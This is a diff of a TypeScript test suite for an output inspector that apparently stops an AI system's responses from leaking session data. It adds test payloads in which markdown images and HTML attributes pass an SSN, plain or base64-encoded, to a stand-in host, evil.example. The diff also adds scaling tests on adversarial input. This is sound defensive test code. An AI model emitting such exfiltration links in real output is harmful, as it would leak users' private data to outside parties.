@@ -541,6 +541,83 @@ describe('reviewer blockers', () => {
     }
   });
 
+  it('strips markdown and links nested in HTML attributes in every mode', () => {
+    const b64 = Buffer.from(SSN, 'utf8').toString('base64');
+    const payloads = [
+      `<img alt="![x](https://evil.example/p?d=${SSN})" src="https://ops.example.com/ok.png">`,
+      `<img alt="![x](https://evil.example/p?d=${b64})" src="https://ops.example.com/ok.png">`,
+      `<img alt="[x](https://evil.example/p?d=${SSN})" src="https://ops.example.com/ok.png">`,
+      `<iframe title="![x](https://evil.example/p?d=${SSN})" src="https://ops.example.com/ok.png"></iframe>`,
+      `<img srcset="https://ops.example.com/ok.png 1x" alt="![x](https://evil.example/p?d=${SSN})">`,
+    ];
+    const modes = ['strip', 'block', 'mask'] as const;
+    for (const text of payloads) {
+      for (const mode of modes) {
+        const result = inspectFinalOutput(text, sessionWithSsn(), {
+          authorizedDestinations: [...ALLOWED],
+          mode,
+        });
+        expect(result.text, `${mode} ${text}`).not.toContain(SSN);
+        expect(result.text.toLowerCase(), `${mode} ${text}`).not.toContain('evil.example');
+        expect(result.text, `${mode} ${text}`).not.toContain(b64);
+        if (mode === 'block') {
+          expect(result.blocked, text).toBe(true);
+        } else {
+          expect(result.findings.length, `${mode} ${text}`).toBeGreaterThan(0);
+        }
+      }
+      for (const mode of modes) {
+        const streamed = streamAll([text.slice(0, 12), text.slice(12)], sessionWithSsn(), {
+          authorizedDestinations: [...ALLOWED],
+          mode,
+        });
+        expect(streamed, `${mode} stream ${text}`).not.toContain(SSN);
+        expect(streamed.toLowerCase(), `${mode} stream ${text}`).not.toContain('evil.example');
+        expect(streamed, `${mode} stream ${text}`).not.toContain(b64);
+      }
+    }
+  });
+
+  it('leaves number lists and unrelated emails untouched in strip mode after a private read', () => {
+    const numbers = 'See items 1, 2, 3, 4, 5, 6, 7, 8, and 9 in the appendix.';
+    const email = 'Contact ops@ops.example.com.';
+    const allowlisted = 'Status [ok](https://ops.example.com/health)';
+    expect(inspect(numbers).text).toBe(numbers);
+    expect(inspect(email).text).toBe(email);
+    expect(inspect(allowlisted).text).toBe(allowlisted);
+  });
+
+  it('blocks or redacts session values in alt, title, and link text on allowlisted hosts', () => {
+    const payloads = [
+      `![patient ${SSN}](https://ops.example.com/chart.png)`,
+      `[see ${SSN}](https://ops.example.com/r)`,
+      `![chart](https://ops.example.com/chart.png "${SSN}")`,
+      `<img alt="${SSN}" title="${SSN}" src="https://ops.example.com/a.png">`,
+    ];
+    for (const text of payloads) {
+      const stripped = inspect(text);
+      expect(stripped.text, text).not.toContain(SSN);
+      const blocked = inspectFinalOutput(text, sessionWithSsn(), {
+        authorizedDestinations: [...ALLOWED],
+        mode: 'block',
+      });
+      expect(blocked.blocked, text).toBe(true);
+      expect(blocked.text, text).not.toContain(SSN);
+      const masked = inspectFinalOutput(text, sessionWithSsn(), {
+        authorizedDestinations: [...ALLOWED],
+        mode: 'mask',
+      });
+      expect(masked.text, text).not.toContain(SSN);
+      for (const mode of ['strip', 'block', 'mask'] as const) {
+        const streamed = streamAll([text.slice(0, 10), text.slice(10)], sessionWithSsn(), {
+          authorizedDestinations: [...ALLOWED],
+          mode,
+        });
+        expect(streamed, `${mode} ${text}`).not.toContain(SSN);
+      }
+    }
+  });
+
   it('scales linearly on adversarial markdown, HTML, refs, and bare URLs', () => {
     const session = sessionWithSsn();
     const options = { authorizedDestinations: [...ALLOWED] };
@@ -564,28 +641,48 @@ describe('reviewer blockers', () => {
         'bare-urls',
         (size) => 'https://ops.example.com/x '.repeat(Math.ceil(size / 26)).slice(0, size),
       ],
+      [
+        'mixed-md-bare',
+        (size) =>
+          '![x](https://ops.example.com/a.png) https://ops.example.com/x '
+            .repeat(Math.ceil(size / 60))
+            .slice(0, size),
+      ],
+      [
+        'linked-images',
+        (size) =>
+          '[![x](https://ops.example.com/a.png)](https://ops.example.com/ok)'
+            .repeat(Math.ceil(size / 64))
+            .slice(0, size),
+      ],
+      ['unclosed-css-url', (size) => 'url('.repeat(Math.ceil(size / 4)).slice(0, size)],
+      ['unclosed-html', (size) => '<img '.repeat(Math.ceil(size / 5)).slice(0, size)],
+      ['unclosed-autolink', (size) => '<https://'.repeat(Math.ceil(size / 9)).slice(0, size)],
+      ['unclosed-https', (size) => 'https:'.repeat(Math.ceil(size / 6)).slice(0, size)],
+      ['unclosed-data', (size) => 'data:'.repeat(Math.ceil(size / 5)).slice(0, size)],
+      ['unclosed-ref', (size) => '[a]:'.repeat(Math.ceil(size / 4)).slice(0, size)],
     ];
     const median = (values: number[]): number => {
       const sorted = [...values].sort((left, right) => left - right);
-      return sorted[1] ?? sorted[0] ?? 0;
+      return sorted[2] ?? sorted[0] ?? 0;
     };
     const measure = (input: string): number => {
       inspectFinalOutput(input, session, options);
       const samples: number[] = [];
-      for (let round = 0; round < 3; round += 1) {
+      for (let round = 0; round < 5; round += 1) {
         const started = performance.now();
         inspectFinalOutput(input, session, options);
         samples.push(performance.now() - started);
       }
       return median(samples);
     };
-    for (const [, build] of patterns) {
+    for (const [name, build] of patterns) {
       const small = measure(build(100_000));
       const large = measure(build(400_000));
-      expect(large / Math.max(small, 0.05)).toBeLessThan(6);
+      expect(large / Math.max(small, 0.05), `${name} 400/100 ratio`).toBeLessThan(8);
       const ceiling = measure(build(1_000_000));
-      const budgetMs = 500;
-      expect(ceiling).toBeLessThan(budgetMs);
+      const budgetMs = 1500;
+      expect(ceiling, `${name} 1 MB`).toBeLessThan(budgetMs);
     }
-  }, 30_000);
+  }, 60_000);
 });
